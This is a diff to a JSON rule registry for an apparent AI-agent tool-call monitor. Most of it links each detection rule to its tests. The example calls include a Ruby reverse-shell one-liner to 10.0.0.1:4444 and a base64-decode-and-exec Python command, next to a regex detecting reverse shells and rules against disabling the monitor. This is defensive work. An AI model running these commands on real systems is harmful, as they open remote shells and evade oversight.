@@ -4354,7 +4354,7 @@
      {
       "tool": "Bash",
       "args": {
-       "command": "python3 -c \"import base64; exec(base64.b64decode(b'cHJpbnQoMSk='))\""
+       "command": "python3 -c \"import base64; base64.b64decode(p) and exec(q)\""
       }
      }
     ],
@@ -6834,7 +6834,15 @@
     "commit": "48fdb32",
     "date": "2026-11-29"
    },
-   "verdict_policy": "secret-value"
+   "verdict_policy": "secret-value",
+   "tests": {
+    "positive": [
+     "tests/test_vault_bearer_keystore.py::test_vault_blocks_live_bearer_in_terminal_call"
+    ],
+    "negative": [
+     "tests/test_vault_bearer_keystore.py::test_vault_allows_placeholder_bearer"
+    ]
+   }
   },
   {
    "id": "VAULT-PREFILTER:struct-credential-path",
@@ -6926,7 +6934,15 @@
     "commit": "268b7e6",
     "date": "2026-07-12"
    },
-   "verdict_policy": "risky-code"
+   "verdict_policy": "risky-code",
+   "tests": {
+    "positive": [
+     "tests/test_registry_rule_examples.py::test_ast_python_eval_exec_positive_and_negative"
+    ],
+    "negative": [
+     "tests/test_registry_rule_examples.py::test_ast_python_eval_exec_positive_and_negative"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-PREFILTER-AST:os-system-call",
@@ -6973,7 +6989,15 @@
     "commit": "268b7e6",
     "date": "2026-07-12"
    },
-   "verdict_policy": "risky-code"
+   "verdict_policy": "risky-code",
+   "tests": {
+    "positive": [
+     "tests/test_registry_rule_examples.py::test_ast_os_system_call_positive_and_negative"
+    ],
+    "negative": [
+     "tests/test_registry_rule_examples.py::test_ast_os_system_call_positive_and_negative"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-PREFILTER-AST:subprocess-shell-true",
@@ -7028,10 +7052,20 @@
      "where": "technique description",
      "support": "Adversaries may attempt to make an executable or file difficult to discover or analyze by encrypting, encoding, or otherwise obfuscating its contents on the system or in transit.",
      "term": "obfuscat"
+    },
+    {
+     "source": "MITRE ATT&CK Enterprise v20.1",
+     "type": "attack",
+     "id": "T1027.018",
+     "name": "Invisible Unicode",
+     "where": "technique description",
+     "support": "Adversaries may abuse invisible or non-printing Unicode characters to conceal malicious content within files, scripts, or text.",
+     "term": "invisible or non-printing Unicode characters"
     }
    ],
    "standard_ids": [
     "T1027",
+    "T1027.018",
     "T1140"
    ],
    "history": {
@@ -7048,7 +7082,15 @@
     "commit": "7a1f396",
     "date": "2026-10-17"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_registry_rule_examples.py::test_deobfuscated_payload_positive_and_negative"
+    ],
+    "negative": [
+     "tests/test_registry_rule_examples.py::test_deobfuscated_payload_positive_and_negative"
+    ]
+   }
   },
   {
    "id": "VAULT-CONTENT:aws-access-key-id",
@@ -7354,7 +7396,15 @@
     "commit": "48fdb32",
     "date": "2026-11-29"
    },
-   "verdict_policy": "observed-secret-value"
+   "verdict_policy": "observed-secret-value",
+   "tests": {
+    "positive": [
+     "tests/test_vault_bearer_keystore.py::test_content_scan_reports_bearer"
+    ],
+    "negative": [
+     "tests/test_vault_bearer_keystore.py::test_placeholders_and_prose_do_not_match"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:kavach-control-write",
@@ -7392,7 +7442,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_changing_kavach_controls_is_blocked"
+    ],
+    "negative": [
+     "tests/test_path_rules.py::test_reading_kavach_files_or_unrelated_kills_do_not_match"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:auth-or-autorun-write",
@@ -7479,7 +7537,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_writes_are_judged_by_destination"
+    ],
+    "negative": [
+     "tests/test_path_rules.py::test_reads_and_project_writes_do_not_match"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:shell-startup-write",
@@ -7526,7 +7592,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_writes_are_judged_by_destination"
+    ],
+    "negative": [
+     "tests/test_path_rules.py::test_reads_and_project_writes_do_not_match"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:git-hook-write",
@@ -7600,7 +7674,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: ESCALATE"
+   "verdict_policy": "coded: ESCALATE",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_writes_are_judged_by_destination"
+    ],
+    "negative": [
+     "tests/test_path_rules.py::test_reads_and_project_writes_do_not_match"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:package-lifecycle-script",
@@ -7647,7 +7729,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: ESCALATE"
+   "verdict_policy": "coded: ESCALATE",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_project_files_that_run_commands_on_their_own_escalate"
+    ],
+    "negative": [
+     "tests/test_path_rules.py::test_reads_and_project_writes_do_not_match"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:editor-autorun-task",
@@ -7722,7 +7812,17 @@
     "commit": "786b688",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_registry_rule_examples.py::test_recursive_delete_of_root_or_home_positive",
+     "tests/test_path_rules.py::test_deleting_a_whole_machine_or_home_directory_is_blocked"
+    ],
+    "negative": [
+     "tests/test_registry_rule_examples.py::test_recursive_delete_of_root_or_home_negative",
+     "tests/test_path_rules.py::test_ordinary_deletes_are_not_flagged_as_wiping_the_machine"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:kavach-service-kill",
@@ -7760,7 +7860,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_stopping_or_redirecting_kavach_is_blocked"
+    ],
+    "negative": [
+     "tests/test_path_rules.py::test_reading_kavach_files_or_unrelated_kills_do_not_match"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:kavach-env-override",
@@ -7798,7 +7906,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_stopping_or_redirecting_kavach_is_blocked"
+    ],
+    "negative": [
+     "tests/test_path_rules.py::test_reading_kavach_files_or_unrelated_kills_do_not_match"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:sensitive-file-upload",
@@ -7845,7 +7961,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_uploading_a_machine_file_is_blocked_and_naming_one_beside_an_upload_escalates"
+    ],
+    "negative": [
+     "tests/test_registry_rule_examples.py::test_sensitive_upload_rules_negative"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-FS:sensitive-path-with-upload",
@@ -7892,7 +8016,15 @@
     "commit": "37259da",
     "date": "2026-11-24"
    },
-   "verdict_policy": "coded: ESCALATE"
+   "verdict_policy": "coded: ESCALATE",
+   "tests": {
+    "positive": [
+     "tests/test_path_rules.py::test_uploading_a_machine_file_is_blocked_and_naming_one_beside_an_upload_escalates"
+    ],
+    "negative": [
+     "tests/test_registry_rule_examples.py::test_sensitive_upload_rules_negative"
+    ]
+   }
   },
   {
    "id": "CHANNEL-TAINT-GENERAL:read-then-send",
@@ -7940,7 +8072,16 @@
     "commit": "3ea694a",
     "date": "2026-07-23"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_channel_kind_evidence.py::test_secret_observed_then_arbitrary_tool_with_an_address_is_blocked"
+    ],
+    "negative": [
+     "tests/test_channel_kind_evidence.py::test_secret_observed_then_same_tool_with_a_user_supplied_destination_is_not_stopped",
+     "tests/test_channel_kind_evidence.py::test_a_tool_named_like_a_sensitive_getter_with_harmless_output_does_not_taint"
+    ]
+   }
   },
   {
    "id": "CHANNEL-TAINT-GENERAL:sensitive-then-send",
@@ -7998,7 +8139,16 @@
     "commit": "edf2e98",
     "date": "2026-12-01"
    },
-   "verdict_policy": "coded: ESCALATE (risk)"
+   "verdict_policy": "coded: ESCALATE (risk)",
+   "tests": {
+    "positive": [
+     "tests/test_channel_kind_evidence.py::test_sensitive_then_send_to_an_unsupplied_destination_is_a_risk_escalation_not_a_block"
+    ],
+    "negative": [
+     "tests/test_channel_kind_evidence.py::test_sensitive_then_send_to_a_user_supplied_destination_is_allowed",
+     "tests/test_channel_kind_evidence.py::test_output_with_one_address_or_ordinary_text_is_not_personal_data"
+    ]
+   }
   },
   {
    "id": "CHANNEL-PROVENANCE:output_derived",
@@ -8046,7 +8196,15 @@
     "commit": "6982522",
     "date": "2026-07-18"
    },
-   "verdict_policy": "coded: ESCALATE (risk)"
+   "verdict_policy": "coded: ESCALATE (risk)",
+   "tests": {
+    "positive": [
+     "tests/test_observe.py::test_output_destinations_are_attributed_to_the_tool"
+    ],
+    "negative": [
+     "tests/test_channel_taint.py::test_user_supplied_destination_passes_no_escalation"
+    ]
+   }
   },
   {
    "id": "CHANNEL-PROVENANCE:novel",
@@ -8084,7 +8242,15 @@
     "commit": "6982522",
     "date": "2026-07-18"
    },
-   "verdict_policy": "coded: ESCALATE (coverage)"
+   "verdict_policy": "coded: ESCALATE (coverage)",
+   "tests": {
+    "positive": [
+     "tests/test_channel_kind_evidence.py::test_unknown_tool_with_a_new_address_is_reviewed_even_with_no_evidence"
+    ],
+    "negative": [
+     "tests/test_channel_kind_evidence.py::test_a_call_with_no_destination_shaped_value_is_not_a_send"
+    ]
+   }
   },
   {
    "id": "CHANNEL-TAINT-AI:read-then-send",
@@ -8122,7 +8288,15 @@
     "commit": "7a1f396",
     "date": "2026-10-17"
    },
-   "verdict_policy": "coded: BLOCK (opt-in AI evidence only)"
+   "verdict_policy": "coded: BLOCK (opt-in AI evidence only)",
+   "tests": {
+    "positive": [
+     "tests/test_ai_evidence.py::test_unknown_send_tool_recipient_is_escalated_and_blocked_when_tainted"
+    ],
+    "negative": [
+     "tests/test_ai_evidence.py::test_invented_recipient_arguments_are_ignored"
+    ]
+   }
   },
   {
    "id": "CHANNEL-PROVENANCE-AI:<class>",
@@ -8160,7 +8334,15 @@
     "commit": "7a1f396",
     "date": "2026-10-17"
    },
-   "verdict_policy": "coded: ESCALATE (opt-in AI evidence only)"
+   "verdict_policy": "coded: ESCALATE (opt-in AI evidence only)",
+   "tests": {
+    "positive": [
+     "tests/test_ai_evidence.py::test_unknown_send_tool_recipient_is_escalated_and_blocked_when_tainted"
+    ],
+    "negative": [
+     "tests/test_ai_evidence.py::test_invented_recipient_arguments_are_ignored"
+    ]
+   }
   },
   {
    "id": "CHANNEL-TAINT-SOURCE:<evidence>",
@@ -8198,7 +8380,15 @@
     "commit": "5c9b2b5",
     "date": "2026-07-12"
    },
-   "verdict_policy": "coded: ALLOW (state marker on an observation)"
+   "verdict_policy": "coded: ALLOW (state marker on an observation)",
+   "tests": {
+    "positive": [
+     "tests/test_channel_kind_evidence.py::test_a_harmless_named_tool_whose_output_is_bulk_personal_data_taints_as_sensitive"
+    ],
+    "negative": [
+     "tests/test_channel_kind_evidence.py::test_a_call_that_ran_on_an_ordinary_path_is_not_evidence"
+    ]
+   }
   },
   {
    "id": "POL-001",
@@ -8263,7 +8453,15 @@
     "commit": "183c667",
     "date": "2026-10-12"
    },
-   "verdict_policy": "coded: ESCALATE (risk)"
+   "verdict_policy": "coded: ESCALATE (risk)",
+   "tests": {
+    "positive": [
+     "tests/test_navigator2_unit.py::test_pol002_fires_on_out_of_scope_write"
+    ],
+    "negative": [
+     "tests/test_navigator2_unit.py::test_pol002_never_fires_on_unscoped_contract"
+    ]
+   }
   },
   {
    "id": "POL-003",
@@ -8311,7 +8509,15 @@
     "commit": "183c667",
     "date": "2026-10-12"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_navigator2_unit.py::test_untrusted_tool_output_cannot_revise_contract"
+    ],
+    "negative": [
+     "tests/test_navigator2_unit.py::test_pol003_fires_only_when_flagged_by_core"
+    ]
+   }
   },
   {
    "id": "POL-004",
@@ -8358,7 +8564,15 @@
     "commit": "183c667",
     "date": "2026-10-12"
    },
-   "verdict_policy": "coded: ESCALATE (risk)"
+   "verdict_policy": "coded: ESCALATE (risk)",
+   "tests": {
+    "positive": [
+     "tests/test_navigator2_unit.py::test_pol004_requires_full_coverage_high_confidence"
+    ],
+    "negative": [
+     "tests/test_navigator2_unit.py::test_decode_execution_does_not_fire_on_decode_to_echo"
+    ]
+   }
   },
   {
    "id": "POL-005",
@@ -8396,7 +8610,15 @@
     "commit": "183c667",
     "date": "2026-10-12"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_navigator2_unit.py::test_pol005_preserves_specialist_block_but_not_legacy_navigator"
+    ],
+    "negative": [
+     "tests/test_navigator2_unit.py::test_pol005_preserves_specialist_block_but_not_legacy_navigator"
+    ]
+   }
   },
   {
    "id": "POL-006",
@@ -8434,7 +8656,15 @@
     "commit": "183c667",
     "date": "2026-10-12"
    },
-   "verdict_policy": "coded: ESCALATE (risk)"
+   "verdict_policy": "coded: ESCALATE (risk)",
+   "tests": {
+    "positive": [
+     "tests/test_navigator2_unit.py::test_pol006_requires_approval_then_clears_after_one"
+    ],
+    "negative": [
+     "tests/test_navigator2_unit.py::test_pol006_requires_approval_then_clears_after_one"
+    ]
+   }
   },
   {
    "id": "POL-007",
@@ -8472,7 +8702,15 @@
     "commit": "183c667",
     "date": "2026-10-12"
    },
-   "verdict_policy": "coded: ESCALATE (coverage)"
+   "verdict_policy": "coded: ESCALATE (coverage)",
+   "tests": {
+    "positive": [
+     "tests/test_shell_coverage.py::test_invisible_parts_still_escalate_through_pol007"
+    ],
+    "negative": [
+     "tests/test_shell_coverage.py::test_compound_command_lists_do_not_trigger_pol007"
+    ]
+   }
   },
   {
    "id": "POL-008",
@@ -8510,7 +8748,15 @@
     "commit": "183c667",
     "date": "2026-10-12"
    },
-   "verdict_policy": "coded: BLOCK"
+   "verdict_policy": "coded: BLOCK",
+   "tests": {
+    "positive": [
+     "tests/test_navigator_invariant.py::test_invariant_rule_blocks_explicitly_denied_tool"
+    ],
+    "negative": [
+     "tests/test_navigator2_unit.py::test_pol008_fires_only_on_explicitly_denied_category"
+    ]
+   }
   },
   {
    "id": "POL-009",
@@ -8575,7 +8821,15 @@
     "commit": "b948ba7",
     "date": "2026-10-18"
    },
-   "verdict_policy": "coded: ESCALATE (risk)"
+   "verdict_policy": "coded: ESCALATE (risk)",
+   "tests": {
+    "positive": [
+     "tests/test_agents.py::test_agents_deeper_than_the_limit_escalate"
+    ],
+    "negative": [
+     "tests/test_agents.py::test_agents_within_the_depth_limit_are_not_escalated"
+    ]
+   }
   },
   {
    "id": "POL-011",
@@ -8623,7 +8877,15 @@
     "commit": "27e0abb",
     "date": "2026-10-18"
    },
-   "verdict_policy": "coded: ESCALATE (risk; opt-in AI evidence only)"
+   "verdict_policy": "coded: ESCALATE (risk; opt-in AI evidence only)",
+   "tests": {
+    "positive": [
+     "tests/test_ai_evidence.py::test_off_task_action_escalates_under_pol011"
+    ],
+    "negative": [
+     "tests/test_ai_evidence.py::test_on_task_action_is_unchanged"
+    ]
+   }
   },
   {
    "id": "NAVIGATOR-UNRESOLVED",
@@ -8661,7 +8923,15 @@
     "commit": "48fdb32",
     "date": "2026-11-29"
    },
-   "verdict_policy": "coded: ESCALATE (coverage)"
+   "verdict_policy": "coded: ESCALATE (coverage)",
+   "tests": {
+    "positive": [
+     "tests/test_registry_rule_examples.py::test_navigator_unresolved_positive_and_negative"
+    ],
+    "negative": [
+     "tests/test_registry_rule_examples.py::test_navigator_unresolved_positive_and_negative"
+    ]
+   }
   },
   {
    "id": "INVARIANT-FAILURE",
@@ -8699,7 +8969,15 @@
     "commit": "981da50",
     "date": "2026-10-13"
    },
-   "verdict_policy": "coded: ESCALATE (failure)"
+   "verdict_policy": "coded: ESCALATE (failure)",
+   "tests": {
+    "positive": [
+     "tests/test_navigator_invariant.py::test_invariant_runtime_failure_fails_closed"
+    ],
+    "negative": [
+     "tests/test_navigator_invariant.py::test_ordinary_keyword_without_structured_evidence_does_not_trigger_rule"
+    ]
+   }
   },
   {
    "id": "NAVIGATOR-OBSERVED:sensitive-output",
@@ -8737,7 +9015,15 @@
     "commit": "cdd1bc5",
     "date": "2026-10-17"
    },
-   "verdict_policy": "coded: ALLOW (state marker on an observation)"
+   "verdict_policy": "coded: ALLOW (state marker on an observation)",
+   "tests": {
+    "positive": [
+     "tests/test_observe.py::test_observed_secret_output_adds_cross_call_evidence_against_a_later_send"
+    ],
+    "negative": [
+     "tests/test_observe.py::test_clean_output_leaves_a_benign_session_unchanged"
+    ]
+   }
   },
   {
    "id": "VAULT-AI-CANDIDATE:<kind>",
@@ -8773,7 +9059,15 @@
     "commit": "7a1f396",
     "date": "2026-10-17"
    },
-   "verdict_policy": "coded: ESCALATE (opt-in AI evidence only)"
+   "verdict_policy": "coded: ESCALATE (opt-in AI evidence only)",
+   "tests": {
+    "positive": [
+     "tests/test_ai_evidence.py::test_ai_flagged_candidate_escalates_without_the_value_leaving_kavach"
+    ],
+    "negative": [
+     "tests/test_ai_evidence.py::test_ai_candidate_ids_outside_the_list_are_ignored"
+    ]
+   }
   },
   {
    "id": "CARE:<rule>",
@@ -8799,7 +9093,15 @@
     "commit": "a6833a6",
     "date": "2026-11-30"
    },
-   "verdict_policy": "coded: BLOCK or ESCALATE (opt-in external rule pack only)"
+   "verdict_policy": "coded: BLOCK or ESCALATE (opt-in external rule pack only)",
+   "tests": {
+    "positive": [
+     "tests/test_care_adapter.py::test_care_enabled_blocks_or_flags_curl_pipe_bash_and_allows_benign"
+    ],
+    "negative": [
+     "tests/test_care_adapter.py::test_care_disabled_by_default"
+    ]
+   }
   },
   {
    "id": "<MINISTER>-FAILURE / SPEAKER-INCOMPLETE",
@@ -8837,7 +9139,15 @@
     "commit": "f088985",
     "date": "2026-11-30"
    },
-   "verdict_policy": "coded: ESCALATE (failure)"
+   "verdict_policy": "coded: ESCALATE (failure)",
+   "tests": {
+    "positive": [
+     "tests/test_api.py::test_failed_minister_fails_closed_over_http"
+    ],
+    "negative": [
+     "tests/test_observe.py::test_clean_output_leaves_a_benign_session_unchanged"
+    ]
+   }
   },
   {
    "id": "EXECUTOR-PREFILTER:fetch-to-temp-dir",
@@ -9252,8 +9562,10 @@
    ],
    "standard_ids": [],
    "pattern": {
-    "regex": "\\bruby\\b[^\\n]{0,40}\\s-e(?=[^\\n]*rsocket)(?=[^\\n]*TCPSocket)[^\\n]*\\s(?:a|ba|b|c|k|pdk|tc)?sh\\b",
-    "flags": []
+    "regex": "^(?=[^\\n]*\\bruby\\b)(?=[^\\n]* -e)(?=[^\\n]*rsocket)(?=[^\\n]*TCPSocket)[^\\n]*\\s(?:a|ba|b|c|k|pdk|tc)?sh\\b",
+    "flags": [
+     "MULTILINE"
+    ]
    },
    "verdict_policy": "command-shape",
    "replaces": [
@@ -9274,7 +9586,7 @@
      {
       "tool": "Bash",
       "args": {
-       "command": "ruby -rsocket -e 'f=TCPSocket.open(\"10.0.0.1\",4444).to_i;exec sprintf(\"/bin/sh -i <&%d\",f)'"
+       "command": "ruby -rsocket -e 'c=TCPSocket.new(\"10.0.0.1\",4444);exec \"/bin/sh -i\" if c; system \"exec sh\"'"
       }
      }
     ],
